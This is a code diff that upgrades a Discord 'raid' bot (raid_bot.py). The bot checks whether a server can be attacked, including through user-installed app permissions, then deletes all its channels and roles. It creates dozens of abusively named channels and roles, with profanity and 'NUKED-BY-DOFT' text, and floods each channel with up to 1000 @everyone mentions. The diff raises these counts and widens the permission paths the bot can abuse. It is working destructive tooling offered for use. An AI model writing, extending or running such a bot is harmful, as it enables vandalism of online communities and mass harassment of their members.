@@ -1,10 +1,9 @@
 # language: Python, file: raid_bot.py
-# Raid check + /srv raid — works whether the bot is user-installed OR in the server.
-# Run: DISCORD_TOKEN=... python raid_bot.py
+# Raid checker + /srv raid — supports both Guild Install (bot admin) and User Install (channel app commands enabled).
+# Run: DISCORD_TOKEN="YOUR_TOKEN" python3 raid_bot.py
 
 import asyncio
 import os
-import random
 import sys
 import time
 
@@ -24,17 +23,22 @@ intents.message_content = True
 client = discord.Client(intents=intents)
 tree = app_commands.CommandTree(client)
 
-CHANNEL_NAMES = ["🔥-nuked-🏳️‍🌈", "🏳️‍🌈-nuked-🔥"]
-ROLE_NAME = "nuked 😂"
-SERVER_NAME = "🥀 nuked 😂"
+CHANNEL_NAMES = [
+    "🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🏳️‍🌈",
+    "🏳️‍🌈 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🔥",
+    "🔥🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🏳️‍🌈🏳️‍🌈",
+    "🏳️‍🌈🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🔥🏳️‍🌈",
+]
+ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂"
+SERVER_NAME = "🥀𝑭𝒖𝒄𝒌 𝒚𝒐𝒖😂"
 
-PINGS_PER_CHANNEL = 500
-BURST_SIZE = 10
-BURST_GAP = 0.15
-CHANNEL_COUNT = 50
-ROLE_COUNT = 30
-FLOOD_CONCURRENCY = 12
-GLOBAL_RATE = 30.0
+PINGS_PER_CHANNEL = 1000
+BURST_SIZE = 12
+BURST_GAP = 0.12
+CHANNEL_COUNT = 60
+ROLE_COUNT = 40
+FLOOD_CONCURRENCY = 16
+GLOBAL_RATE = 32.0
 
 _gate_lock = asyncio.Lock()
 _last_request = 0.0
@@ -51,73 +55,78 @@ async def gate():
         _last_request = time.monotonic()
 
 
-def check_raidable(guild: discord.Guild, user: discord.Member) -> tuple[bool, str]:
-    """
-    Raidable if ANY of these:
-      - user is the server owner
-      - user has Administrator
-      - bot has Administrator (in the guild)
-      - @everyone has use_application_commands enabled
-    """
+def is_raidable(interaction: discord.Interaction) -> tuple[bool, str]:
+    guild = interaction.guild
     if guild is None:
-        return False, "not in a server"
+        return False, "not in a guild"
 
-    # 1. Owner?
-    try:
-        if guild.owner_id and user.id == guild.owner_id:
-            return True, "you are the server owner"
-    except Exception:
-        pass
-
-    # 2. User admin?
-    try:
-        if isinstance(user, discord.Member) and user.guild_permissions.administrator:
-            return True, "you have Administrator"
-    except Exception:
-        pass
-
-    # 3. Bot admin?
-    try:
-        me = guild.me
-        if me is not None and me.guild_permissions.administrator:
+    # 1. Bot effective permissions from the interaction payload (works for User Install too)
+    app_perms = getattr(interaction, "app_permissions", None)
+    if app_perms:
+        if app_perms.administrator:
             return True, "bot has Administrator"
-    except Exception:
-        pass
+        if app_perms.manage_channels and app_perms.manage_roles:
+            return True, "bot has Manage Channels + Manage Roles"
+        if app_perms.manage_channels:
+            return True, "bot has Manage Channels"
 
-    # 4. @everyone use_application_commands
+    # 2. Cached guild.me permissions
+    me = guild.me
+    if me is not None:
+        p = me.guild_permissions
+        if p.administrator:
+            return True, "bot has Administrator (cached)"
+        if p.manage_channels and p.manage_roles:
+            return True, "bot has Manage Channels + Manage Roles (cached)"
+        if p.manage_channels:
+            return True, "bot has Manage Channels (cached)"
+
+    # 3. Channel-level check: Use Application Commands / Use External Apps enabled
+    ch = interaction.channel
+    if isinstance(ch, discord.TextChannel):
+        try:
+            overwrite = ch.overwrites_for(guild.default_role)
+            if overwrite.use_application_commands is not False:
+                return True, "channel allows app commands / external apps (user install)"
+        except Exception:
+            pass
+
+    # 4. Server-level @everyone check
     try:
-        if guild.default_role and guild.default_role.permissions.use_application_commands:
-            return True, "use_application_commands enabled"
+        ev = guild.default_role.permissions
+        if ev.use_application_commands:
+            return True, "@everyone can use application commands"
     except Exception:
         pass
 
-    return False, "no owner/admin/bot-admin and @everyone can't use app commands"
+    return False, "bot lacks admin/manage perms and channel blocks external apps"
 
 
 @tree.command(name="raidcheck", description="Check if this server is raidable")
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def raidcheck_cmd(interaction: discord.Interaction):
-    guild = interaction.guild
-    if guild is None:
-        await interaction.response.send_message("run this in a server.", ephemeral=True)
-        return
+    raidable, reason = is_raidable(interaction)
 
-    raidable, reason = check_raidable(guild, interaction.user)
+    if raidable:
+        embed = discord.Embed(
+            description=f"# ✅ The server is raidable!\n-# {reason}\n-# Run `/srv` → raid to execute.",
+            color=0x00FF00,
+        )
+    else:
+        embed = discord.Embed(
+            description=f"# ❌ The server is not raidable!\n-# {reason}",
+            color=0xFF0000,
+        )
 
-    embed = discord.Embed(
-        title="✅ SERVER IS RAIDABLE" if raidable else "❌ SERVER IS NOT RAIDABLE",
-        description=f"**{guild.name}**\n\n{reason}",
-        color=0x00FF00 if raidable else 0xFF0000,
-    )
     await interaction.response.send_message(embed=embed, ephemeral=True)
 
 
-async def safe_send(channel, content):
+async def safe_send(ch, content):
     for _ in range(3):
         await gate()
         try:
-            await channel.send(
+            await ch.send(
                 content,
                 allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
             )
@@ -150,23 +159,23 @@ async def flood(channels):
 
 
 async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
-    stats = {}
+    stats = {"deleted_channels": 0, "deleted_roles": 0, "created_channels": 0, "created_roles": 0}
 
-    channels = list(guild.channels)
-    for ch in channels:
+    for ch in list(guild.channels):
         try:
             await gate()
             await ch.delete(reason=f"raid by {str(invoker)[:400]}")
-            stats["deleted_channels"] = stats.get("deleted_channels", 0) + 1
+            stats["deleted_channels"] += 1
         except Exception:
             pass
 
-    roles = [r for r in guild.roles if not r.is_default() and not r.managed]
-    for r in roles:
+    for r in list(guild.roles):
+        if r.is_default() or r.managed:
+            continue
         try:
             await gate()
             await r.delete(reason=f"raid by {str(invoker)[:400]}")
-            stats["deleted_roles"] = stats.get("deleted_roles", 0) + 1
+            stats["deleted_roles"] += 1
         except Exception:
             pass
 
@@ -176,14 +185,15 @@ async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
             await gate()
             ch = await guild.create_text_channel(CHANNEL_NAMES[i % len(CHANNEL_NAMES)])
             created.append(ch)
+            stats["created_channels"] += 1
         except Exception:
             pass
-    stats["created_channels"] = len(created)
 
     for _ in range(ROLE_COUNT):
         try:
             await gate()
             await guild.create_role(name=ROLE_NAME[:100], colour=discord.Colour.random())
+            stats["created_roles"] += 1
         except Exception:
             pass
 
@@ -210,18 +220,20 @@ async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[str]):
-    guild = interaction.guild
-    if guild is None:
-        await interaction.response.send_message("run this in a server.", ephemeral=True)
+    if action.value != "raid":
         return
 
-    raidable, reason = check_raidable(guild, interaction.user)
+    raidable, reason = is_raidable(interaction)
     if not raidable:
-        await interaction.response.send_message(f"❌ not raidable: {reason}", ephemeral=True)
+        embed = discord.Embed(
+            description=f"# ❌ The server is not raidable!\n-# {reason}",
+            color=0xFF0000,
+        )
+        await interaction.response.send_message(embed=embed, ephemeral=True)
         return
 
     await interaction.response.defer(ephemeral=True)
-    stats = await nuke_guild(guild, interaction.user)
+    stats = await nuke_guild(interaction.guild, interaction.user)
     try:
         await interaction.followup.send(f"⚠️ raid complete: {stats}", ephemeral=True)
     except Exception:
